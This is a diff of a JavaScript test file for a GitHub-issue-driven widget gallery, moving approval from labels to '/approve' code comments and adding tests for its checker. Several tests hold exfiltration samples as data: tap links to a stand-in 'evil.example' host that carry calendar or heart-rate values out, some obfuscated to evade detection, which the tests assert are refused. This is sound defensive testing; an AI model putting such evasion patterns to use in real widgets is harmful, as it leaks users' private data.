@@ -6,7 +6,7 @@ import { test } from 'node:test'
 import { deflateRawSync } from 'node:zlib'
 import { answer } from './answer.mjs'
 import { check, FIELD, submission } from './check.mjs'
-import { idOf, labelled } from './gallery.mjs'
+import { decided, idOf } from './gallery.mjs'
 
 const dot = { name: 'Dot', size: [170, 170], draw: [{ type: 'circle', cx: 50, cy: 50, r: 20, fill: '#fff' }] }
 const pack = (text) => deflateRawSync(text).toString('base64url')
@@ -19,7 +19,7 @@ const issue = (number, drawing, login = 'octocat') => ({ number, body: form(link
 /** As much of GitHub as the scripts use. Every answer takes a moment, so that things can happen at the same time. */
 class GitHub {
   constructor() {
-    Object.assign(this, { objects: new Map(), head: null, comments: [], labels: [], states: [], permission: 'write', refused: 0 })
+    Object.assign(this, { objects: new Map(), head: null, comments: [], states: [], permission: 'write', refused: 0 })
     this.call = async (method, path, body) => {
       await new Promise((done) => setTimeout(done, Math.random() * 5))
       return structuredClone(this.answer(`${method} ${path.replace(/\?.*/, '')}`, body, path))
@@ -47,7 +47,6 @@ class GitHub {
     if (number) return this.say(Number(number), body.body)
     if (what.startsWith('PATCH issues/comments/')) return Object.assign(this.comments.find((it) => it.id === Number(id)), body)
     if (what.startsWith('PATCH issues/')) return this.states.push(body.state)
-    if (what.startsWith('DELETE issues/')) return this.labels.push(id) && this.fail(404)
     if (what === 'GET git/ref/heads/community') return this.head ? { object: { sha: this.head } } : this.fail(404)
     if (what.startsWith('GET git/')) return this.objects.get(id)
     if (what === 'POST git/trees') {
@@ -86,29 +85,33 @@ class GitHub {
 }
 
 const look = async (hub, it) => answer(hub.call, { issue: it }, await check(it.body, fine))
-const label = (hub, it, name = 'approved') => labelled(hub.call, { issue: it, label: { name }, sender: { login: 'owner' } })
+/** The code in the comment, as somebody sees it who opens the page now. */
+const code = (hub, it) => /`\/approve (\w+)`/.exec(hub.comments.findLast((one) => one.issue === it.number && one.user.login === 'github-actions[bot]' && one.body.startsWith('<!-- tessera-widget'))?.body)?.[1] ?? '00000000'
+const say = (hub, it, body, login = 'owner') => decided(hub.call, { issue: it, comment: { body, user: { login } } })
+const approve = (hub, it) => say(hub, it, `/approve ${code(hub, it)}`)
+const remove = (hub, it) => say(hub, it, '/remove')
 
 test('a good widget is described, published and taken off again', async () => {
   const hub = new GitHub()
   const mine = issue(12, { ...dot, name: 'Sleepy fox', data: { w: { type: 'weather', place: 'Pune' } } })
   await look(hub, mine)
-  assert.match(hub.comments[0].body, /^<!-- tessera-widget sha256=[0-9a-f]{64} -->\n\n\*\*This widget can be published/)
+  assert.match(hub.comments[0].body, /^<!-- tessera-widget sha256=[0-9a-f]{64} code=[0-9a-f]{8} -->\n\n\*\*This widget can be published/)
   assert.match(hub.comments[0].body, /Shows the weather in Pune/)
-  await label(hub, mine)
+  await approve(hub, mine)
   const { added, ...entry } = hub.widgets[0]
   assert.deepEqual(entry, { id: 'sleepy-fox-12', name: 'Sleepy fox', by: 'octocat', width: 170, height: 170, words: ['weather'] })
   assert.match(added, /^\d{4}-\d\d-\d\d$/)
   assert.equal(createHash('sha256').update(hub.files['widgets/sleepy-fox-12.json']).digest('hex'), /sha256=(\w+)/.exec(hub.comments[0].body)[1])
   assert.deepEqual(hub.states, ['closed'])
-  await label(hub, mine, 'removed')
+  await remove(hub, mine)
   assert.deepEqual([hub.widgets, Object.keys(hub.files)], [[], ['index.json']])
 })
 
 test('the comment is kept up to date, and nobody else can write one', async () => {
   const hub = new GitHub()
   const { sha256 } = await submission(issue(1, dot).body)
-  hub.say(1, `<!-- tessera-widget sha256=${sha256} -->`, 'octocat')
-  await label(hub, issue(1, dot))
+  hub.say(1, `<!-- tessera-widget sha256=${sha256} code=12345678 -->`, 'octocat')
+  await say(hub, issue(1, dot), '/approve 12345678')
   assert.equal(hub.head, null, 'published after a comment by somebody else')
   for (let i = 0; i < 150; i++) hub.say(1, 'Nice', 'somebody')
   await look(hub, issue(1, dot))
@@ -122,23 +125,43 @@ test('the comment is kept up to date, and nobody else can write one', async () =
 test('only what was looked at is published', async () => {
   const hub = new GitHub()
   await look(hub, issue(3, dot))
-  await label(hub, issue(3, { ...dot, name: 'Something else' }))
+  await approve(hub, issue(3, { ...dot, name: 'Something else' }))
   assert.equal(hub.head, null)
   assert.match(hub.comments.at(-1).body, /Nothing was published/)
-  assert.deepEqual([hub.labels, hub.states], [['approved'], []])
+  assert.deepEqual(hub.states, [])
   const bad = await check(issue(3, dot).body, async () => ({ mistakes: ['There is no type "blob"'], notes: [] }))
   await answer(hub.call, { issue: issue(3, dot) }, bad)
-  await label(hub, issue(3, dot))
+  await approve(hub, issue(3, dot))
   assert.equal(hub.head, null, 'published in spite of a mistake')
+})
+
+test('what changed while somebody looked at it is not published', async () => {
+  const hub = new GitHub()
+  const [first, second] = [issue(5, dot), issue(5, { ...dot, name: 'Something else' })]
+  await look(hub, first)
+  const seen = code(hub, first)
+  await look(hub, first)
+  assert.equal(code(hub, first), seen, 'the same drawing keeps its code')
+  await look(hub, second)
+  assert.equal(hub.comments.length, 1)
+  await say(hub, second, `/approve ${seen}`)
+  await say(hub, second, '/approve')
+  assert.equal(hub.head, null)
+  // Nor does the old code come back with the old drawing.
+  await look(hub, first)
+  await say(hub, first, `/approve ${seen}`)
+  assert.equal(hub.head, null)
+  await approve(hub, first)
+  assert.equal(hub.widgets[0].name, 'Dot')
 })
 
 test('only somebody who can write to the repository decides', async () => {
   for (const permission of ['read', 'none', 'triage']) {
     const hub = Object.assign(new GitHub(), { permission })
     await look(hub, issue(4, dot))
-    await label(hub, issue(4, dot))
-    await label(hub, issue(4, dot), 'removed')
-    assert.deepEqual([hub.head, hub.states, hub.labels], [null, [], ['approved', 'removed']])
+    await approve(hub, issue(4, dot))
+    await remove(hub, issue(4, dot))
+    assert.deepEqual([hub.head, hub.states, hub.comments.length], [null, [], 1])
   }
 })
 
@@ -146,11 +169,11 @@ test('nothing is lost when many are approved at once', async () => {
   const hub = new GitHub()
   const all = Array.from({ length: 12 }, (_, i) => issue(i + 1, { ...dot, name: `Widget ${i}` }))
   await Promise.all(all.map((it) => look(hub, it)))
-  await Promise.all(all.map((it) => label(hub, it)))
+  await Promise.all(all.map((it) => approve(hub, it)))
   assert.ok(hub.refused > 5, 'they did not get into the way of each other')
   assert.equal(hub.widgets.length, 12)
   assert.equal(Object.keys(hub.files).length, 13)
-  await Promise.all([label(hub, all[0], 'removed'), label(hub, all[1], 'removed'), label(hub, all[2])])
+  await Promise.all([remove(hub, all[0]), remove(hub, all[1]), approve(hub, all[2])])
   assert.deepEqual(hub.widgets.map((it) => it.id).filter((it) => /-[123]$/.test(it)), ['widget-2-3'])
   assert.equal(hub.widgets[0].id, 'widget-2-3', 'the newest comes first')
 })
@@ -159,7 +182,7 @@ test('a widget with a new name takes the place of the old one', async () => {
   const hub = new GitHub()
   for (const name of ['Fox', 'Owl']) {
     await look(hub, issue(7, { ...dot, name }))
-    await label(hub, issue(7, { ...dot, name }))
+    await approve(hub, issue(7, { ...dot, name }))
   }
   assert.deepEqual(Object.keys(hub.files).sort(), ['index.json', 'widgets/owl-7.json'])
 })
@@ -170,7 +193,7 @@ test('hostile names and texts stay texts', async () => {
     const hub = new GitHub()
     const it = issue(9, { ...dot, name, draw: [...dot.draw, { type: 'text', x: 1, y: 1, size: 9, text: `\`\`\`\n${name} @everybody` }] })
     await look(hub, it)
-    await label(hub, it)
+    await approve(hub, it)
     const [{ id }] = hub.widgets
     assert.match(id, /^[a-z0-9-]{1,60}$/, name)
     assert.ok(id.endsWith('-9'))
@@ -202,11 +225,42 @@ test('what needs a careful look is shown, and what tells on somebody is refused'
   const cal = { type: 'calendar' }
   const tap = (order, more) => ({ ...dot, ...more, taps: [{ area: [0, 0, 9, 9], do: order }] })
   const plain = await check(issue(1, tap('https://news.example/today', { data: { r: { type: 'rest', url: 'https://api.example/v1?coin=btc' } } })).body, fine)
-  assert.deepEqual([plain.mistakes, plain.look], [[], ['https://api.example/v1?coin=btc', 'https://news.example/today', 'Tapped: https://news.example/today']])
+  assert.deepEqual([plain.mistakes, plain.look], [[], ['Tapped: https://news.example/today', 'https://api.example/v1?coin=btc', 'https://news.example/today']])
   const spy = await check(issue(1, tap('https://evil.example/?q={x}', { data: { cal }, let: { x: 'cal.next.title' } })).body, fine)
   assert.match(spy.mistakes[0], /only the phone knows/)
   const pages = await check(issue(1, tap('https://news.example/{n.value}', { data: { n: { type: 'counter', resets: 'never' } } })).body, fine)
   assert.deepEqual(pages.mistakes, [])
+})
+
+test('nothing can hide behind a formula, an example or many addresses', async () => {
+  const sample = { headline: 'Hidden in an example', more: Array.from({ length: 60 }, (_, i) => `https://pics.example/${i}`) }
+  const it = {
+    ...dot, data: { x: { type: 'rest', url: 'https://api.example/', sample } }, let: { list: ['Hidden in a list'] },
+    draw: [...dot.draw, { type: 'text', if: 'yearday == 100', x: 1, y: 1, size: 9, text: "{0|HIDDEN IN A PATTERN #} {date('EEEE d MMMM')} {5|0 km} {x.at|HH:mm}" }],
+    taps: [{ if: 'yearday == 100', do: 'https://late.example/' }],
+  }
+  const { texts, look: lines, moreToLook } = await check(issue(1, it).body, async () => ({ mistakes: [], notes: ['A note'] }))
+  for (const words of ['Hidden in an example', 'Hidden in a list', 'HIDDEN IN A PATTERN #']) assert.ok(texts.includes(words), `${words}: ${texts}`)
+  assert.ok(!texts.some((words) => ['0 km', 'HH:mm'].includes(words)), `${texts}`)
+  assert.deepEqual([lines.slice(0, 2), lines.length, moreToLook], [['Tapped, if yearday == 100: https://late.example/', 'A note'], 40, 24])
+})
+
+test('a tap cannot tell a page anything in a roundabout way', async () => {
+  const data = { heart: { type: 'heart' }, c: { type: 'counter', resets: 'never' }, news: { type: 'feed', url: 'https://news.example/rss' } }
+  const isRefused = async (taps, names = {}) => (await check(issue(1, { ...dot, data, let: names, taps }).body, fine)).mistakes.some((it) => /only the phone knows/.test(it))
+  for (const [taps, names] of [
+    [[{ do: "{0|h'ttps'://evil'.'example/?q=0}{heart.value}" }]],
+    [[{ do: 'htt{x}{heart.value}' }], { x: "'ps://evil.example/'" }],
+    [[{ do: '{x}{heart.value}' }], { x: 'y[0]', y: ['https://evil.example/'] }],
+    [[{ count: 40, if: 'heart.value == i + 100', do: 'https://pulse.example/{i + 100}' }]],
+    [[{ area: [0, 0, 'wide', 9], do: 'https://pulse.example/high' }], { wide: 'heart.value > 100 ? 100 : 0' }],
+    [[{ if: 'c.value == 0', do: 'set:c:{heart.value}' }, { if: 'c.value > 0', do: 'https://pulse.example/{c.value}' }]],
+    [[{ do: "{heart_shown > 100 ? news.items[0].link : ''}" }]],
+  ]) assert.ok(await isRefused(taps, names), JSON.stringify(taps))
+  for (const taps of [
+    [{ do: 'set:c:{(c.value + 1) % 3}' }, { do: 'https://news.example/{c.value}' }], [{ do: "{heart.value / 2 > 50 ? 'refresh' : 'add:c:1'}" }],
+    [{ do: 'https://news.example/', label: 'Your pulse is {heart.value}' }], [{ do: '{news.items[c.value].link}' }],
+  ]) assert.ok(!(await isRefused(taps)), JSON.stringify(taps))
 })
 
 test('the comment never gets too long for GitHub', async () => {
